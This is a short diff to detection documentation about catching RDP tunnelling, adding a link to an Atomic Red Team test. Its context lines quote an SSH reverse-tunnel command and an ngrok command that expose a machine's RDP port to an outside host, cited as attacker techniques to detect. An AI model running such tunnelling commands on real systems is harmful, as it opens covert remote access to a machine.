@@ -156,7 +156,7 @@ Event 4624 isn't the only log with the loopback address. Mandiant lists events 2
 ssh.exe -N -R 13389:127.0.0.1:3389 nobody@192.0.2.10
 ```
 
-Atomic Red Team's T1572 test for ngrok runs `ngrok.exe tcp 3389`, which that rule doesn't cover. You catch ngrok when somebody logs on through it, with the loopback rule.
+[Atomic Red Team](/docs/detection-as-code/deployment#run-one-atomic-by-hand)'s T1572 test for ngrok runs `ngrok.exe tcp 3389`, which that rule doesn't cover. You catch ngrok when somebody logs on through it, with the loopback rule.
 
 ## Sigma rules on GitHub
 
